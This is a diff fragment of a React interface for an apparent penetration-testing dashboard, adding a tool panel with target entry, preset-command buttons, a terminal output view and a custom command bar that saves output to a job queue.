+                        <div style={{fontSize:9,color:'#ffaa00',fontFamily:'monospace'}}>{t.progress}%</div>
+                      )}
+                      <div style={{fontSize:8,color:{[STATUS.PENDING]:'#445566',[STATUS.INSTALLING]:'#ffaa00',[STATUS.INSTALLED]:'#00ff88',[STATUS.RUNNING]:'#00cfff',[STATUS.FAILED]:'#ff4466'}[t.status],background:'#0a0f1e',border:`1px solid ${BORDER}`,padding:'2px 8px',borderRadius:8,letterSpacing:1}}>
+                        {t.status}
+                      </div>
+                      {t.status===STATUS.PENDING    && <button onClick={()=>install(t.id)} style={{background:'#1a1000',border:'1px solid #ffaa00',color:'#ffaa00',padding:'4px 12px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1}}>⬇ INSTALL</button>}
+                      {t.status===STATUS.INSTALLED  && <button onClick={()=>start(t.id)}   style={{background:'#001a0a',border:'1px solid #00ff88',color:'#00ff88',padding:'4px 12px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1}}>▶ START</button>}
+                      {isRunning                    && <button onClick={()=>stop(t.id)}    style={{background:'#1a0010',border:'1px solid #ff4466',color:'#ff4466',padding:'4px 12px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1}}>■ STOP</button>}
+                    </div>
+                  </div>
+                  {isInstalling && (
+                    <div style={{height:3,background:BORDER,borderRadius:2,overflow:'hidden',marginBottom:8}}>
+                      <div style={{height:'100%',width:`${t.progress}%`,background:t.color,transition:'width 0.3s'}}/>
+                    </div>
+                  )}
+                  {/* Target input */}
+                  <div style={{display:'flex',gap:6,alignItems:'center'}}>
+                    <span style={{fontSize:9,color:'#334455',letterSpacing:1,whiteSpace:'nowrap'}}>TARGET:</span>
+                    <input
+                      value={toolTarget}
+                      onChange={e=>setToolTarget(e.target.value)}
+                      placeholder="IP address / hostname / URL / CIDR range (e.g. 192.168.1.1)"
+                      style={{flex:1,background:BG3,border:`1px solid ${toolTarget?t.color+'66':BORDER}`,color:'#c8d8e8',padding:'5px 10px',borderRadius:4,fontSize:10,fontFamily:'monospace',outline:'none'}}
+                    />
+                    <button onClick={()=>setToolTarget('')} style={{background:'transparent',border:`1px solid ${BORDER}`,color:'#334455',padding:'4px 8px',borderRadius:4,cursor:'pointer',fontSize:9}}>✕</button>
+                  </div>
+                  <div style={{fontSize:8,color:'#1a2840',marginTop:4,fontFamily:'monospace'}}>
+                    ⚠ Only use on systems you own or have written authorization to test. Unauthorized pentesting is illegal.
+                  </div>
+                </div>
+
+                {/* Two-panel: preset commands LEFT, terminal output RIGHT */}
+                <div style={{flex:1,display:'flex',overflow:'hidden'}}>
+
+                  {/* Preset commands */}
+                  <div style={{width:260,borderRight:`1px solid ${BORDER}`,display:'flex',flexDirection:'column',overflow:'hidden',flexShrink:0}}>
+                    <div style={{padding:'6px 10px',borderBottom:`1px solid ${BORDER}`,fontSize:9,color:'#334455',letterSpacing:2,fontFamily:'monospace',flexShrink:0}}>
+                      ⚡ PRESET COMMANDS {cmds.length===0&&'(custom tool)'}
+                    </div>
+                    {cmds.length===0 ? (
+                      <div style={{flex:1,display:'flex',alignItems:'center',justifyContent:'center',color:'#1a2840',fontSize:10,fontFamily:'monospace',textAlign:'center',padding:20}}>
+                        Use the command<br/>bar below to run<br/>custom commands
+                      </div>
+                    ) : (
+                      <div style={{flex:1,overflowY:'auto',padding:'4px 6px'}}>
+                        {cmds.map(cmd=>(
+                          <div key={cmd.n} style={{marginBottom:4}}>
+                            <button
+                              onClick={()=>runPreset(typeof cmd.cmd==='function'?cmd.cmd(toolTarget||'<target>'):cmd.cmd)}
+                              disabled={!toolTarget}
+                              style={{
+                                width:'100%',textAlign:'left',padding:'7px 10px',
+                                background: toolTarget ? BG2 : '#050709',
+                                border:`1px solid ${toolTarget?BORDER:'#0d1525'}`,
+                                borderLeft:`3px solid ${toolTarget?t.color+'66':'#1a2840'}`,
+                                color: toolTarget ? '#c8d8e8' : '#223344',
+                                borderRadius:4,cursor: toolTarget?'pointer':'not-allowed',fontSize:10,
+                                fontFamily:'monospace',display:'flex',alignItems:'center',gap:8,
+                                transition:'all .1s',
+                              }}
+                            >
+                              <span style={{color:'#334455',fontSize:9,minWidth:16}}>{cmd.n}.</span>
+                              <span style={{flex:1}}>
+                                <div style={{fontSize:10,marginBottom:1}}>{cmd.label}</div>
+                                <div style={{fontSize:8,color:'#334455',lineHeight:1.3}}>{cmd.desc}</div>
+                              </span>
+                              <span style={{fontSize:7,color:t.color+'88',background:t.color+'11',padding:'1px 5px',borderRadius:3,letterSpacing:0.5,flexShrink:0}}>{cmd.tag}</span>
+                            </button>
+                          </div>
+                        ))}
+                      </div>
+                    )}
+                    {!toolTarget && cmds.length>0 && (
+                      <div style={{padding:'6px 10px',borderTop:`1px solid ${BORDER}`,fontSize:8,color:'#334455',fontFamily:'monospace',flexShrink:0}}>
+                        ↑ Enter a target above to enable commands
+                      </div>
+                    )}
+                  </div>
+
+                  {/* Terminal output + command input */}
+                  <div style={{flex:1,display:'flex',flexDirection:'column',overflow:'hidden'}}>
+                    <div style={{padding:'4px 10px',borderBottom:`1px solid ${BORDER}`,fontSize:9,color:'#334455',letterSpacing:2,fontFamily:'monospace',flexShrink:0,display:'flex',justifyContent:'space-between'}}>
+                      <span>TERMINAL OUTPUT</span>
+                      <button onClick={()=>setToolOutput(o=>({...o,[t.id]:[]}))} style={{background:'transparent',border:'none',color:'#334455',cursor:'pointer',fontSize:8,letterSpacing:1}}>CLEAR</button>
+                    </div>
+                    <div style={{flex:1,overflowY:'auto',padding:10,fontFamily:'monospace',fontSize:10,lineHeight:1.9,background:'#030508'}}>
+                      {out.length===0 ? (
+                        <div style={{color:'#1a2840',textAlign:'center',paddingTop:30,lineHeight:2.5}}>
+                          <div style={{fontSize:22,marginBottom:8}}>{t.icon}</div>
+                          <div>Enter a target IP/URL above</div>
+                          <div>then click a preset command</div>
+                          <div style={{fontSize:9,color:'#111a22',marginTop:8}}>or type a custom command below</div>
+                        </div>
+                      ) : out.map((line,i)=>(
+                        <div key={i} style={{color:
+                          line.startsWith('[+]')?'#00ff88':
+                          line.startsWith('[!]')?'#ff8800':
+                          line.startsWith('[*]')?'#00cfff':
+                          line.startsWith('[-]')?'#ff4466':
+                          '#445566'
+                        }}>{line}</div>
+                      ))}
+                    </div>
+                    {/* Custom command bar */}
+                    <div style={{padding:'8px 10px',borderTop:`1px solid ${BORDER}`,background:BG2,flexShrink:0,display:'flex',gap:6}}>
+                      <span style={{color:'#00ff88',fontFamily:'monospace',fontSize:11,lineHeight:'28px',flexShrink:0}}>$</span>
+                      <input
+                        value={toolCmdInput}
+                        onChange={e=>setToolCmdInput(e.target.value)}
+                        onKeyDown={e=>e.key==='Enter'&&runCustom()}
+                        placeholder={`${t.name.toLowerCase()} --help  (press Enter to run)`}
+                        style={{flex:1,background:'transparent',border:'none',color:'#c8d8e8',fontFamily:'monospace',fontSize:10,outline:'none'}}
+                      />
+                      <button onClick={runCustom} style={{background:'transparent',border:`1px solid ${BORDER}`,color:'#00ff88',padding:'3px 10px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1,fontFamily:'monospace'}}>RUN</button>
+                      {out.length>0 && (
+                        <button onClick={()=>{
+                          const job={
+                            id:jobCounter.current++,type:'custom',label:`${t.name} custom`,
+                            icon:t.icon,tool:t.id,target:toolTarget,
+                            cmd:toolCmdInput||`${t.id} run`,notes:'From tool panel',
+                            status:JOB_STATUS.DONE,created:new Date().toLocaleTimeString(),
+                            started:new Date().toLocaleTimeString(),finished:new Date().toLocaleTimeString(),
+                            output:[...out],est:'manual',
+                          };
+                          setJobs(j=>[...j,job]);
+                          setWorkTab('jobs');
+                          setActiveTool(null);
+                          showToast(`✅ Output saved to Job Queue`,'#00ff88');
+                        }} style={{background:'transparent',border:`1px solid #00cfff44`,color:'#00cfff',padding:'3px 10px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1,fontFamily:'monospace'}}>💾 SAVE</button>
+                      )}
+                    </div>
+                  </div>
+                </div>
+              </div>
+            );
+          })()}
+
+          {/* ── WORK TABS (hidden when tool panel is open) ── */}
           {/* ── JOB QUEUE TAB ── */}
-          {workTab==='jobs' && (
+          {!activeTool && workTab==='jobs' && (
             <div style={{flex:1,display:'flex',flexDirection:'column',overflow:'hidden'}}>
 
               {/* Add Job Form */}
@@ -804,7 +1155,7 @@ export default function App() {
           )}
 
           {/* ── COMMANDS TAB ── */}
-          {workTab==='launcher' && (
+          {!activeTool && workTab==='launcher' && (
             <div style={{flex:1,overflow:'hidden',display:'flex',flexDirection:'column'}}>
               <CommandLibrary
                 onAddJob={(jobData) => {
@@ -833,7 +1184,7 @@ export default function App() {
           )}
 
           {/* ── AI TAB ── */}
-          {workTab==='ai' && (
+          {!activeTool && workTab==='ai' && (
             <div style={{flex:1,overflow:'hidden',display:'flex',flexDirection:'column'}}>
               <AIAssistant
                 onOpenSettings={()=>setShowAISettings(true)}
